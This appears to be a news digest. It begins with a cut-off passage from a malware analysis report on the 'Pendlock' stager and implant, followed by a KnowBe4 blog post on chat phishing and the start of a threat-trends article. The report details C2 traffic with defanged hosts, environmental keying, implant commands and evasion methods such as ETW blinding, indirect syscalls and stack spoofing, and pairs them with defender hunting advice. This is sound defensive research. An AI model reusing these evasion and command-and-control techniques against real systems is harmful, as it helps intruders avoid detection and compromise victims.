+The main text introduces this lock. This is the mechanism. KcInst32.dll reads one property of its environment and computes its SHA-256:
+
+build 2 reads the name of its host executable;
+
+build 3 reads the machine’s Active Directory DNS domain name.
+
+The loader compares that hash with one embedded in the build. On a mismatch it returns silently and does nothing further, and the host process keeps running. On a match, it derives the payload’s AES-128-CBC key and IV from SHA-256 of the keyed value plus a salt stored in the payload file’s header. AES is the standard symmetric cipher, CBC is a mode that chains each encrypted block to the one before it, and the IV (initialization vector) is a starting value that makes identical data encrypt differently. Because the key comes from the keyed value, and that value is not stored in the loader, the payload cannot be decrypted without knowing it. For build 3, that value is the victim’s domain name.
+
+A payload keyed to a domain name opens on any machine in that domain. Build 2’s key, a file name, was not specific to the victim at all. With build 3, a copy of the loader and its payload taken outside the victim’s domain does nothing in a generic analysis environment.
+
+From the first attempt, the chain was triggered by a Windows service controlled remotely from another internal host, which means the operator already held administrative rights on the affected system and a foothold elsewhere in the network. The stager’s compile date does not count as preparation: it was compiled about three weeks before the first launch, but it is most likely a template with the per-victim configuration filled in on request.
+
+Figure 5. How the loader decides: it hashes a property of its environment and decrypts the payload only if the hash matches the one built into it
+
+Appendix B: The Pendlock Stager in Detail
+
+The unknown.ico delivered with build 3 decrypts to 154 KB of Donut shellcode. We decrypted the Donut instance offline. It uses Chaskey in counter mode (Chaskey-CTR, a lightweight block cipher run as a stream cipher), with the master key and counter stored in the instance. Inside is a PE (Portable Executable, the Windows program file format) compressed with aPLib (a small compression library popular with packers). Donut maps and runs it inside msiexec.exe.
+
+That PE is the Pendlock stager: a Rust executable of about 200 KB, compiled on 2026-09-20 at 04:22 UTC. Its PDB name is stager.pdb; a PDB is a debug-symbol file whose name the compiler embeds in the binary. Rust is a compiled systems language whose binaries are still less familiar to many analysis tools than C or C++.
+
+Pendlock Stager Transport: Mbed TLS Over Raw Winsock
+
+The stager carries a statically linked copy of Mbed TLS (a compact open-source TLS library), limited to TLS 1.2. It runs over plain Winsock sockets (the low-level Windows networking interface) and does not use WinHTTP or WinINet, the standard Windows HTTP libraries. Monitoring that hooks those libraries to see web requests therefore sees nothing of the registration traffic. The stager can also tunnel through an HTTP CONNECT proxy (a web request that asks a proxy to open a tunnel to another host).
+
+It resolves the C2 hostname itself. First it sends plain DNS queries over UDP port 53 to 1.1.1.1, then to 8.8.8.8. If both fail, it tries DNS-over-HTTPS (DoH, DNS queries carried inside encrypted web requests) with the same two providers. Only then does it fall back to the Windows resolver. A network that forces all DNS through an internal resolver and blocks direct outbound DNS therefore pushes the stager onto paths that defenders can log.
+
+Defender action: Alert on endpoints, especially servers, sending DNS over UDP 53 directly to 1.1.1.1 or 8.8.8.8, or DoH requests to those resolvers, when policy routes DNS through internal resolvers, and hunt for the WorkspaceCloud-SDK/4.2.1 User-Agent and POST /api/v2/sdk/init at proxies that inspect TLS.
+
+Pendlock Stager Registration and Host Fingerprint
+
+The registration request carries the encrypted host fingerprint:
+
+POST /api/v2/sdk/init HTTP/1.1 Host: d26sgldutjtny4[.]cloudfront[.]net Content-Type: application/json X-SDK-Version: 4.2.1 User-Agent: WorkspaceCloud-SDK/4.2.1 Content-Length: <n> Connection: close {"fp":"<build ID>","d":"<hex>"}
+
+Despite its name, fp is not the fingerprint. It is the plaintext build ID from the configuration, and in both stager builds we have it equals the first 16 hex digits of the SHA-256 of that build’s AES key. It tells the C2 which build is calling and therefore which key decrypts the rest. The real fingerprint is in d: a 12-byte nonce, the AES-256-GCM ciphertext and a 16-byte authentication tag, hex-encoded. AES-GCM is an authenticated encryption mode that both hides data and detects tampering. The key is the 32-byte key from the configuration, used directly with no derivation.
+
+The fingerprint holds:
+
+Field
+
+Meaning
+
+Host name
+
+the computer’s short NetBIOS name (the legacy single-label Windows computer name)
+
+AD domain
+
+the DNS name of the machine’s Active Directory domain
+
+Process ID
+
+the ID of the process hosting the stager
+
+Host process image name
+
+the file name of that process
+
+MAC address
+
+the network adapter’s hardware address (UK build only)
+
+The Italian stager build sends a smaller set, without the MAC address. Adding it in the UK build gave the back end what it needs for MAC-based keying, one of the implant’s keying modes.
+
+Pending, Denied, Payload: The Pendlock Approval Gate
+
+The C2’s reply decides what happens next:
+
+Reply
+
+Stager behavior
+
+HTTP 200, 256 bytes or less, contains “pending”
+
+Sleep 14.6 to 25.4 seconds (14600 + rand() % 10801 ms), then ask again
+
+HTTP 200, 256 bytes or less, contains “denied”
+
+Exit
+
+HTTP 200, more than 256 bytes
+
+The encrypted implant: decrypt with the same AES-256-GCM key, check for a valid PE, map it in memory, wipe its PE headers, call the DLL entry point and then the Execute export. If the decrypted reply is not a valid PE, exit
+
+Error or anything else
+
+Sleep 14.6 to 25.4 seconds and retry; after three consecutive failures, discard the cached C2 address and resolve the name again
+
+Pendlock Stager Configuration: Dead-Drop Switch and an Unused Proxy Setting
+
+The stager’s configuration is a fixed-layout plaintext block in its .data section, starting with a fixed magic value. It holds the C2 host, port and TLS flag, a dead-drop enable switch at offset 0x0D5, the AES-256-GCM key for the fingerprint and payload, the registration URI, the build ID, a 32-byte PSK (pre-shared key, a secret built into both the malware and the server) for the dead-drop, the dead-drop URL and markers, and the proxy settings.
+
+The UK build’s values: C2 d26sgldutjtny4[.]cloudfront[.]net:443 with TLS and registration URI /api/v2/sdk/init. Each build has its own build ID and AES key; the IDs are in the public IOC repository.
+
+Dead-drop support, switched off. The stager can fetch its C2 address from the GitHub dead-drop instead of its configuration. In that mode it downloads the page, extracts the text between the two markers, Base64-decodes it and decrypts it with a key derived from the PSK. Both stager builds we recovered, UK and Italian, have the switch at 0x0D5 turned off. They still carry the URL (hxxps://github[.]com/RonaldCMalcolm1983/staticPage), the markers (listed in the public IOC repository) and the PSK.
+
+An internal proxy address that is never used. The UK stager configuration, and the implant configuration we recovered, both carry an internal private (RFC 1918) proxy address on the non-standard port 56981. We have redacted the address. Proxy mode is set to 1 in both, and both programs use the proxy only when that byte is 2, so as delivered neither would have used it.
+
+The setting has two possible readings, and we cannot settle between them:
+
+A development or testing leftover. The proxy is off in every sample we have, including those that carry an address, and the same non-standard port appears in builds for both victims.
+
+A pivot the operator planned. The address differs between the UK samples and the Italian ones, which suggests per-build configuration. The UK machines were on 192.168.x.x addresses, which fits a proxy inside the victim’s network. But 192.168 is the most common private range, so it does not prove it.
+
+We do not know what listens on port 56981, and we do not count the setting as evidence that the operator knew the victim’s network.
+
+Appendix C: The Pendlock Implant in Detail
+
+The implant is a 515 KB Rust DLL (PDB name implant.pdb, rustc commit 4a4ef493), compiled on 2026-09-20 at 04:32 UTC, ten minutes after the UK stager. Its main entry point is the Execute export, which the stager calls after DllMain. Its source paths include src\jobs\*.rs, src\inject\ppid_spoof.rs, src\dead_drop.rs, src\link.rs, src\syscall.rs and src\machine.rs.
+
+The Configuration Block and Its Key
+
+The configuration is a 1,024-byte block (CONFIG_BLOB) encrypted with AES-128-ECB, a basic AES mode that encrypts each block independently. Decrypted, it starts with the magic DE C0 AD DE BE EF CA FE. The 16-byte key is split across four exported symbols, CONFIG_KEY_PART_0 to CONFIG_KEY_PART_3. These are four dwords (4-byte values) stored inside the .text section, so decompilers show them as inline constants rather than as reads of exported data. A template key, or a block that fails to decrypt, makes the implant fall back to a built-in default of 127.0.0.1:8443, a remnant of the builder.
+
+In the UK build, the block holds the C2 host d26sgldutjtny4[.]cloudfront[.]net on port 443 with TLS on, the 32-byte PSK (shared across all builds seen), a 10-second sleep with 27% jitter, proxy mode 1 (unused) with the redacted internal address, and the dead-drop URL and markers. The fields the rest of this section relies on are:
+
+Offset
+
+Field
+
+UK Build
+
+0x008
+
+dead-drop mode
+
+0 (off)
+
+0x238 / 0x239
+
+indirect syscalls / stack spoofing
+
+on / on
+
+0x23C / 0x240
+
+keying mode / SHA-256 of the expected value
+
+1 (computer name) / 32 bytes
+
+Across both deployments, we decrypted eight implant files. Two of them contain the same implant: one was extracted from a memory dump and carries trailing data. That makes seven distinct implants, all listed in the public IOC repository. The dead-drop mode is 0 in every one of them.
+
+Environmental Keying: Locked to One Computer Name
+
+After decrypting its configuration, the implant reads the keying mode at 0x23C:
+
+Mode
+
+Value hashed
+
+0
+
+none (keying off)
+
+1
+
+computer name (GetComputerNameW)
+
+2
+
+MAC address of the first Ethernet adapter, as 12 lower-case hex characters
+
+3
+
+DNS domain (GetComputerNameExW)
+
+It hashes the value with SHA-256 and compares it with the 32 bytes at 0x240. On a mismatch it calls ExitProcess(0) before any evasion or network code runs. The UK configuration uses mode 1, the computer name.
+
+A function-level diff shows how small the version 2.5.3 change is. 1,240 of 1,243 functions are identical. The change consists of two new functions, the keying check from src\machine.rs and the SHA-256 helper it calls, plus a modified startup routine that calls them. Imports, command set and protocol are unchanged. In the 2.5.2 configurations, the bytes that 2.5.3 uses for keying are zero, like the rest of the unused tail of the block, and the 2.5.2 code does not read them, so the new fields fitted into the existing format. Version 2.5.3 and the MAC-reporting stager were compiled on the same day, ten minutes apart, which indicates the two changes were developed together.
+
+Figure 6. How the implant checks the host: it opens its own settings with a key shipped in the file, then runs only if the computer name matches the value sealed inside
+
+C2 Protocol and the Static PSK
+
+The implant keeps up the “WorkspaceCloud SDK” disguise: JSON requests with X-SDK-Version: 4.2.1 and Accept: application/json, and an optional switch to a WebSocket channel (a persistent two-way connection upgraded from an HTTP request).
+
+Its own TLS client, not WinHTTP. The source paths name six transport modules: http.rs (WinHTTP), tcptls.rs (HTTP over raw TCP with the implant’s own TLS client, tls.rs), ws_raw.rs (WebSocket over the same raw TLS), and smb_bind.rs and tcp_bind.rs for peer-to-peer child links. The request routine picks the transport from the TLS byte of the configured C2 record. Every recovered build has TLS set to 1, so every C2 request, the WebSocket channel and the HTTPS fetch of the GitHub dead-drop page all run on the implant’s own statically linked Mbed TLS stack over raw Winsock.
+
+As in the stager (Appendix B), none of that traffic passes through WinHTTP, WinINet or SChannel (the Windows built-in TLS provider), so monitoring that hooks those libraries, or that relies on SChannel telemetry or on ETW (Event Tracing for Windows, the logging framework many security tools read to observe process behavior), sees only raw TCP connections to port 443.
+
+WINHTTP.dll is in the implant’s import table and is loaded as soon as the stager maps the implant, and the main routine opens a WinHTTP session with the SDK user agent WorkspaceCloud-SDK/4.2.1 (Windows NT; x64). In the recovered builds no request is ever sent on it. The WinHTTP path supports plain HTTP only, so a build configured without TLS would still rely on the inner AES-GCM layer.
+
+The hand-built POST template carries no User-Agent. The GET used for the dead-drop page and for DoH sends a truncated one: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36.
+
+Name resolution follows the same order as the stager: cache or literal IP, plain DNS to 1.1.1.1 then 8.8.8.8, DoH (1.1.1.1/dns-query, then 8.8.8.8/resolve), and finally getaddrinfo.
+
+The endpoints are:
+
+Endpoint
+
+Purpose
+
+POST /api/v2/sync/pull
+
+Check-in and task polling; the encrypted check-in travels in sync_token
+
+POST /api/v2/telemetry/batch
+
+Task results, wrapped as fake metrics events
+
+GET /api/v2/stream?client_id=…
+
+WebSocket upgrade: auth / auth_ok, results, a periodic checkin message at most every 30 seconds, and resumable download control (download_resume, download_abort, download_complete)
+
+The traffic key. The key is derived as HKDF-SHA256 (HKDF is a standard function that turns one secret into encryption keys) from the PSK, with salt c2-framework-psk-salt-v1 and info c2-encryption-key. The output is a 32-byte AES-256-GCM key. Each message is a 12-byte nonce, the ciphertext and a 16-byte tag, Base64-encoded inside the JSON; inside, a one-byte header selects optional compression and the body carries a list of typed messages.
+
+The PSK, and therefore the derived key, was the same in every build we recovered from both deployments. We are not publishing its value. Researchers who need more detail can reach us at decode@bitdefender.com. Because the key is static, anyone who can see the HTTP bodies can decrypt them. That is how we read check-ins found in memory dumps from the Italian deployment. None of the implants we recovered pins the server certificate.
+
+The check-in is a series of type-length-value fields carrying the host profile: host name, domain\user, IP addresses, process and OS details, integrity level (the Windows trust level a process runs at), sleep settings, implant version and code page.
+
+Commands
+
+The dispatcher handles 40 command IDs; unknown IDs get the reply Unknown command type 0x.... By capability:
+
+Group
+
+Commands
+
+Execution
+
+shell (cmd.exe /c, as a background job), interactive shell (10-minute idle timeout), run, jobs, jobkill
+
+Files
+
+ls, cd, pwd, cat (up to 512 KB), mkdir, rm, drives, upload, resumable download
+
+Processes and injection
+
+ps; inject (PID, method, shellcode); spawn into a sacrificial process; kill via NtTerminateProcess
+
+In-memory tooling
+
+execute-assembly, run-pe
+
+Tokens and privileges
+
+make_token, steal_token, getuid, rev2self, getsystem
+
+Credentials and lateral movement
+
+pth through a Mimikatz PE supplied with the command; peer-to-peer links to child implants
+
+Collection
+
+screenshot, keylogger, clipboard monitor, sessions (WTSEnumerateSessions)
+
+Control
+
+sleep (interval and jitter), exit, WebSocket upgrade and downgrade
+
+Sacrificial processes and PPID spoofing. The spawn command starts a sacrificial process at a path the operator chooses. The default is WerFault.exe, with msiexec.exe as the fallback if the path is missing, and one injection method uses ping.exe. Optionally, the process can be created under a running service named by the operator. This is PPID spoofing (forging a process’s apparent parent so it looks like a child of a legitimate program).
+
+In-memory .NET and PE execution. execute-assembly runs a .NET program in memory without writing it to disk, returning output over a named pipe (a Windows channel that processes use to talk to each other) named ea_*. run-pe does the same for an unmanaged Windows executable (pipe rp_*).
+
+Tokens. make_token, steal_token and rev2self create, take and drop Windows access tokens, the objects that define which user a thread acts as. getsystem creates three things together: a named pipe \\.\pipe\svchost_<8 hex>, a batch file C:\Users\Public\<8 hex>.bat, and a temporary service T9Svc<8 hex> that runs the batch file and connects back to the pipe. All three are temporary. The design is consistent with named-pipe token impersonation, where the implant takes over the SYSTEM token of the service that connects to its pipe. The same design appears in OpsAgent.
+
+Pass-the-hash. pth runs a copy of Mimikatz (a widely used open-source credential-theft tool) supplied with the command, using its sekurlsa::pth module. Pass-the-hash is authenticating with a stolen password hash instead of the password. The implant does not carry Mimikatz itself.
+
+Peer-to-peer links. The implant can link to child implants over TCP (LNK: / UNL:) and over SMB named pipes (LNS: / UNS:), SMB being the Windows file-sharing protocol, so a machine without internet access can be controlled through one that has it.
+
+Collection through helper code. The implant has no capture code of its own for screenshots, keystrokes or clipboard contents. It starts helper shellcode sent by the C2 in a user session and relays its output. The capability therefore does not show up in static analysis of the implant alone. File, process and session listing cover discovery, and uploads and downloads move data over the C2 channel.
+
+Evasion
+
+We confirmed each of these techniques in the disassembly.
+
+ETW blinding without patching. The implant sets a hardware breakpoint in debug register Dr0 (one of the CPU’s hardware breakpoint registers) on ntdll!NtTraceEvent, the function that emits ETW events (ntdll is the core Windows system library that wraps kernel calls). It then registers a vectored exception handler, a process-wide callback that runs whenever an exception occurs. When the breakpoint fires, the handler sets RAX (the register that holds a function’s return value) to 0 and emulates a return, so the event is dropped and no byte of ntdll is modified. The breakpoint covers only the implant’s main thread, not the worker threads it creates. This is always on.
+
+Indirect system calls. A system call is the instruction through which a program asks the Windows kernel to act. Security tools often watch these calls by modifying (“hooking”) the small ntdll stubs that make them. The implant works out the system call numbers of 16 Nt* functions by sorting the Zw* exports by address. If a stub is hooked, it takes the number from a neighboring stub (within 32 positions either way). It then makes the call through a syscall; ret sequence inside ntdll itself, so the call appears to come from ntdll. If its self-test fails, the implant exits. Configuration flag 0x238 controls this.
+
+Call-stack spoofing. Some security tools judge a sensitive call by the chain of functions that led to it. The implant builds synthetic BaseThreadInitThunk and RtlUserThreadStart frames so its sensitive calls appear to come from a normal thread (implant::stack_spoof::full_spoof_stub). This needs both flags, 0x238 and 0x239.
+
+String obfuscation. API names are XOR-encoded with a rolling key, b ^ (k ^ 0x4B), where k starts at 5 and increases by 23 per byte.
+
+Memory-only operation. The stager loads the implant reflectively and wipes its PE headers after mapping, so no implant file exists on disk and the in-memory image lacks the header that memory scanners often look for.
+
+No persistence. The implant installs no autostart mechanism of its own.
+
+Dead-Drop Path
+
+The implant contains the same GitHub dead-drop logic as the stager (src\dead_drop.rs). If the mode byte at 0x008 is 1, it uses the dead-drop at startup and again after more than nine consecutive failed check-ins. It fetches the page, takes the text between the markers, Base64-decodes it, decrypts it with the HKDF-derived key, and reads a new record made of a 64-byte host, a port and a TLS flag. In every configuration we decrypted the mode is 0 and the C2 address is hard-coded. The repository nevertheless holds Rust-format records, so builds with the dead-drop turned on very likely exist. None was recovered in this case.
+
+Defender action: Hunt for processes with a hardware breakpoint set on ntdll!NtTraceEvent, or with a registered vectored exception handler pointing into unbacked (fileless) memory, and for WerFault.exe, msiexec.exe or ping.exe instances whose parent is a service process and that hold outbound TCP 443 connections.
+
+Appendix D: The Italian Deployment
+
+The Italian material comes from memory dumps submitted by a third party that point to an organization in Italy, together with several implant DLLs from the same source. We do not know who submitted them. What we know about the hosts comes from the artefacts themselves: the memory dumps, the decrypted check-ins and data left on the heap. The dumps decode with exactly the same tools and keys as the UK material. The Donut instance yields a Rust stager with a configuration block carrying the same PSK, dead-drop URL and markers as the UK build, and the same HKDF-derived traffic key decrypts the check-ins found in both dumps.
+
+The Italian C2 is a different CloudFront distribution, d35htktbyt7nxc[.]cloudfront[.]net. That same host name is also one of the Rust-format records published on the GitHub dead-drop, which independently ties the two deployments to the same back end.
+
+Pendlock in wsmprovhost.exe: The Italian Chain
+
+The memory dumps come from wsmprovhost.exe, the WinRM plugin host, on two machines, one of them a server. WinRM (Windows Remote Management) is Microsoft’s remote administration service, so its plugin host is a process that defenders expect to run with high privileges and make network connections.
+
+Normally the WinRM service starts wsmprovhost.exe with the -Embedding switch. In both dumps it ran without that switch, as SYSTEM in session 0 (the isolated Windows session where services run). The process’s own shim data, the compatibility record Windows keeps per process, names C:\Program Files\TCacheGen_x64.exe, which we read as its creator. We did not recover that file. The launcher evidently created wsmprovhost.exe only to inject into it, choosing a binary expected to run as SYSTEM and to talk to the network. Unlike the UK chain, we saw no side-loaded loader and no encrypted payload file on disk: the launcher appears to inject directly.
+
+The sacrificial processes on the two machines were created on 16 September 2026, around 10:54 UTC, about 13 seconds apart by each host’s own clock. The two machines may not have synchronized clocks, so the gap is approximate. One possible reading is remote execution across the network, for example through a remote service, a scheduled task or a management tool, rather than separate user actions. We do not know what started TCacheGen_x64.exe. On the server, the first C2 check-in was built less than four seconds after the sacrificial process was created.
+
+Both dumps hold the same stager build (compiled 2026-08-27). The decompressed copy left in Donut’s buffer matches the stager decoded from the shellcode byte for byte, apart from the headers Donut wipes. The mapped image also matches once relocations and the import table are accounted for, except for a 37-byte block of runtime state.
+
+Each dump also holds the raw implant DLL as downloaded. The two files are the same version 2.5.2 code (compiled 2026-09-14) but carry different configuration keys, so the C2 was already re-keying every download in September. The heap next to one of them held an encrypted sync_token. With the static traffic key it decrypts to that host’s check-in, running as SYSTEM with implant version 2.5.2.
+
+Figure 7. The Italian chain: an unrecovered launcher feeds the stager into a Windows Remote Management host process; here the implants did run
+
+More Hosts Behind the Italian Pendlock C2
+
+Besides the two hosts with memory dumps, three more implant DLLs point to further activity behind d35htktbyt7nxc[.]cloudfront[.]net:
+
+Version 2.5.2, probably a cloned server. It carries an internal proxy address on port 56981, switched off as in the UK builds. Its heap tail holds a network adapter with the same interface GUID as the dumped Server 2022 VM, and an address in that VM’s subnet. Identical adapter GUIDs survive when a VM is cloned without generalization (sysprep, the Windows tool that prepares a machine image for cloning), so this is probably another victim host cloned from the same template.
+
+Version 2.5.2, a third machine. Rebuilt from a mapped image, its live import pointers show system DLL base addresses that match neither dumped host. The image has intact PE headers, which the stager would have wiped, unlike the stager-mapped copies in the dumps, so it may come from an analysis system rather than a victim.
+
+Version 2.5.3, keying off. An intact file, with no memory-carving artefacts, served by the Italian C2 with keying turned off. The C2 was still serving payloads after 20 September. We cannot tell whether this copy went to a real host.
+
+The Italian intrusion therefore covered at least two hosts, and probably three or four.
+
+Comparing the UK and Italian Pendlock Deployments
+
+Italy
+
+United Kingdom
+
+Date of execution
+
+2026-09-16
+
+2026-10-13 to 2026-10-22
+
+Our data
+
+Submitted samples
+
+Own investigation; implant recovered from the C2
+
+Outcome on the host
+
+implants running and beaconing (memory dumps)
+
+every loader attempt detected and blocked
+
+Suspected initial access
+
+unknown
+
+internal AhsayCBS system (speculative)
+
+Launcher
+
+TCacheGen_x64.exe (not recovered), SYSTEM
+
+service to kcinst.exe (not recovered), driven from another host
+
+Loader
+
+none seen
+
+KcInst32.dll, side-loaded, three builds
+
+Injection host
+
+new wsmprovhost.exe
+
+new hidden, suspended msiexec.exe
+
+Stager build
+
+2026-08-27
+
+2026-09-20
+
+Fingerprint
+
+host name, AD domain, PID, image name
+
+the same, plus MAC address
+
+C2
+
+d35htktbyt7nxc[.]cloudfront[.]net
+
+d26sgldutjtny4[.]cloudfront[.]net
+
+Implant
+
+v2.5.2 (2026-09-14), no keying
+
+v2.5.3 (2026-09-20), computer-name keying
+
+PSK, dead-drop URL, markers
+
+shared
+
+Between the two intrusions, the operator made three changes. Each victim got its own CloudFront distribution and its own stager build ID. Environmental keying appeared, absent in Italy and layered in the UK: the loader keyed to the domain and the implant to the computer name. And the fingerprint grew to include the MAC address. The core stayed the same: code base, protocol, PSK and dead-drop. The stager changed in only two functions and the implant in three, which is consistent with one developer hardening a working toolkit after its first deployment rather than with two operators sharing tools.
+
+Defender action: Alert on wsmprovhost.exe started without -Embedding or by any parent other than the WinRM service host, particularly when it then makes outbound connections to *.cloudfront.net.
+
+Appendix E: OpsAgent, Orion and the linkinforeg.exe Test Harness
+
+The dead-drop page holds encrypted records in two more marker schemes besides the Rust one, and they belong to two more implants. These are submitted samples only, and we have no record of either OpsAgent or Orion running on a victim of our own. Published research reports OpsAgent in attacks (see the main text).
+
+File
+
+Size
+
+Compiled (UTC)
+
+Linked by
+
+linkinforeg.exe (test harness)
+
+5.8 MB
+
+2026-04-07 10:15
+
+same Donut payload as OpsAgent
+
+“foo” wrapper
+
+695 KB
+
+2026-04-07 08:11
+
+same Donut payload
+
+Donut shellcode
+
+695 KB
+
+n/a
+
+inside both wrappers
+
+OpsAgent C++ 5.2.8
+
+1.6 MB
+
+2026-03-03 05:50
+
+dead-drop URL and markers
+
+Orion (Linux ELF)
+
+8.6 MB
+
+n/a (Go 1.24.1)
+
+C2 address shared with the dead-drop
+
+OpsAgent C++ 5.2.8 and the GitHub Dead-Drop
+
+OpsAgent is a C++ Windows RAT. Its RTTI namespace (run-time type information, class names the compiler leaves in the binary) is OpsAgent::, with classes such as AgentCore, WebSocketChannel, LinkManager, SocksManager and SmbLinkedAgent, which gives the family its name.
+
+The dead-drop as its primary C2 source. For OpsAgent the dead-drop is not a fallback: it controls whe
+
+### [Chat Isn't Safer Than Email. It Just Gets Trusted Faster.](https://blog.knowbe4.com/chat-isnt-safer-than-email.-it-just-gets-trusted-fasterchat-safer-email-trusted-faster)
+2026-12-15 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> Prabhakaran R and Jeewan Singh Jalal made that case in a recent KnowBe4 Threat Lab post on how attackers exploit the perceived safety of chat platforms
+
+Chat is not safer than email. It is trusted more quickly, and attackers have noticed. Prabhakaran R and Jeewan Singh Jalal made that case in a recent KnowBe4 Threat Lab post on how attackers exploit the perceived safety of chat platforms.
+
+Picture a busy restaurant kitchen on a Saturday night. Tickets arrive from front of house. A supplier shouts through the back door that the sea bass is short. The printer reels out orders from the delivery app, and a small screen that’s been hastily nailed to the wall posts requests from a new automated booking system.
+
+The head chef doesn't slow down to verify any of it. If it's on the pass, it's an order. That is just how a kitchen works, well at least one which needs to get a couple of hundred orders out before closing time.
+
+Your chat window works the same way. You receive messages from colleagues, maybe external people have the ability to message you. On top of that, any connected app like your calendar will send you a nudge about an upcoming meeting, a ticketing bot, or an alert that a file has been shared. Then AI agents entering the chat too. Some of these may be approved by your organization, others may be from ones you or a colleague connected because it served a particular purpose.
+
+The challenge is that they all arrive in the same font, and with the same notification sound. Meaning that any of the four different kinds of sender gets filtered in our brains the same way.
+
+While organizations have spent years educating people on the risks that lie in emails, the same awareness hasn’t carried over to chat. Generally people trust the channel, not the message.
+
+Couple this with the fact that chat is built on speed. Leaving a message on read feels faintly rude, and replying "can you confirm this is really you?" feels even ruder.
+
+Going back to the restaurant kitchen analogy, a forged ticket doesn't need to be clever. It simply needs to blend in with all the other tickets. If you add on a prompt such as, “it’s one of our regulars and they need it as quick as you can chef” the dish is out of the door without any questions.
+
+Email attackers chase that feeling too. KnowBe4's 2026 Phishing Threat Trends Report (Vol. 8) describes attackers who "stopped faking infrastructure and started borrowing it." That means genuine login pages, genuine consent screens, genuine platforms. In its examples, the person checked exactly what we taught them to check, and everything passed because everything was real.
+
+The old checklist of red flags have even less relevance in chat. There's no odd sender domain to hover over or the need for a long winded, “I hope this email finds you well.”
+
+An agent reading a channel is a different threat because it reads text and may act on it, so plain text can be a payload. Nobody needs to trick the chef if they can trick the screen into printing the ticket.
+
+The same report shows attackers already working on this, weaponizing AI brands and agentic infrastructure with lures about updating agents and authorizing API keys, including a 6.6x surge in attacks prompting people to update their packages.
+
+If we look forward a year or two: Your agent books a meeting with their agent. Their agent shares a document your agent summarizes. A person sees only the summary and approves the next step, because it came from something inside their own workspace. Agents end up on both sides of the conversation, and the person in the middle only sees a small portion.
+
+Why now? In a few short years work moved into chat, integrations became free and frictionless, and agents arrived because everyone was told to find a use for them. Nobody redesigned the trust model and nobody re-evaluated their risk posture. It’s akin to the restaurant hastily bolting more screens to the wall.
+
+That makes it a workforce problem rather than a chat problem. The digital workforce (people and AI agents) is what's being targeted, and attackers don't respect channel boundaries. A lure starts in the inbox, moves to a chat message from a "new IT contractor" and ends with a phone call. Each hop resets the suspicion of whoever receives it.
+
+Defenses, meanwhile, tend to be organized by channel. One tool watches email. Another, if you're lucky, watches collaboration. Agents hardly get governed, and if they do, it’s usually by a spreadsheet.
+
+Native controls on chat platforms, such as labels flagging external senders, are a genuinely useful baseline and deserve credit. But they don't follow the conversation once it moves, so the unit of defense has to be the person and the conversation across multiple channels.
+
+That’s why we need to be treating email, collaboration, agents and training as one platform rather than four purchases. KnowBe4 groups these as Attack Simulation & Training, Email & Collaboration Security and Agent Security, and the most value comes from all the layers working together, because each covers a hole the others can't see. Email is the launchpad while collaboration is where more people actually talk. Agent governance is knowing which screens are bolted to the wall and what they're allowed to print. Training has to teach principles that cross all the channels, enabling people to report, verify out of band, and slow down precisely when pressured to hurry.
+
+Joined up, those layers can see what separate tools can't. Someone phished by email and then messaged in chat by the same campaign is one story. Seen in fragments, it's two unrelated non-events.
+
+More channels are coming, more agents will be connected, and the pass will only get busier. The kitchens that cope aren't the ones with the slowest chef. They're the ones where anyone, from the head chef to the weekend teenager on the dish station, can shout "hang on, who ordered this?" and nobody rolls their eyes.
+
+### [Gallery Exhibition ‘Birds of the World’ – WWT London](https://news.google.com/rss/articles/CBMingFBVV95cUxNa3V0Z19LVDNremo4TFVYd19Pa3NvaVdTY0lIUWZOUElIT3JVR0VqUG93Q3lnSU8xeVJoSHJjcXh4NmpQVXlDNUZCT2VGQlo1YVVoZU81dmdQbnhfeDVBSVJPWTVNOWxRYmFWVUpINVVRcEJrQ0ctbDVPSDVxQllaNGxHQm9WV1gwMlZLZlV1bUx5NkdiZzVleTB2T3g2dw?oc=5)
+2026-12-15 · Google News: WWT · WWT
+Evidence: aggregator · aggregator only · no text
+
+### [Accenture: Cyber Losses Could Reach US$299bn a Year by 2030](https://news.google.com/rss/articles/CBMiqwFBVV95cUxPUU5TNkVwVl9uSmhyM2JZejF6YlN4YkpUNDc1UUFGWkZtRjJCZzBKaFVQdjdXb29tWEw5RG13bXIxY1M0TWREeHFNQ04yQ1JzT0NXLWhEYzVzTGp3X1VpNTRXMlNoY0V0ZVhfM29hQTkzTFRRd01udlgwVGxfR05NeUxKdk1KWlJZZjU4elJTanZhcW9XLUtoMlp6UW5oOXhvRnRrZWljWkRrQWc?oc=5)
+2026-12-15 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [2026 Cyber Threat Trends No SOC Can Afford to Ignore in 2027](https://thehackernews.com/2026/12/2026-cyber-threat-trends-no-soc-can.html)
+2026-12-15 · The Hacker News
+Evidence: press · single source · full text
+
+> Close detection gaps around the threats that gained ground in 2026 so your SOC can contain them before they disrupt critical operations in 2027
+
+By Q4 2026, EvilTokens and Forg365 accounted for 38.8% of tracked phishing detections in ANY.RUN’s data. Loaders also overtook infostealers in the broader 2026 rankings. For SOC teams, both shifts make it more important to establish what happened after the first alert. Did someone grant an attacker access to a corporate account? Did the loader launch another payload?
+
+ANY.RUN’s 2026 Threat Report draws on 5.9 million Sandbox analyses and examines activity across six industries. For security leaders setting 2027 priorities, the findings show where to review detection coverage and what evidence analysts need to act, from a reported phishing link to a suspicious AI installer.
+
+Phishing Kit Rankings Shifted in 2026
+
+Tycoon’s share of tracked phishing-kit detections fell from 52.44% in 2025 to 18.83% in 2026. Sneaky2FA was close behind at 18.76%.
+
+ANY.RUN’s top eight phishing kits in 2026, compared with their 2025 detection shares
+
+EvilTokens, Kali365, and Forg365 were new entries in ANY.RUN’s 2026 phishing rankings. EvilTokens and Forg365 took the top two spots in the report’s Q4 observations, making them priorities for closer monitoring in 2027.
+
+EvilTokens shows what a static URL check can miss. The phishing page’s encrypted content appeared only after the browser rendered it. The page directed users to Microsoft’s legitimate device sign-in flow, where following the instructions could unknowingly grant an attacker access to their account. That sequence is visible in the EvilTokens Sandbox session.
+
+EvilTokens device-code phishing page in ANY.RUN Interactive Sandbox
+
+If your SOC relies on URL reputation or static checks, add behavioral analysis to phishing triage in 2027. In ANY.RUN Interactive Sandbox, analysts can follow redirects and see what a page asks users to do. That gives Tier 1 evidence to reach a verdict sooner and decide whether to investigate a Microsoft 365 account for unauthorized access.
+
+Use behavior-based analysis to speed up triage and give your SOC more time to contain the threats that gained ground in 2026.
+
+Prepare Your SOC for 2027
+
+Loaders Overtook Infostealers. What Did They Launch?
+
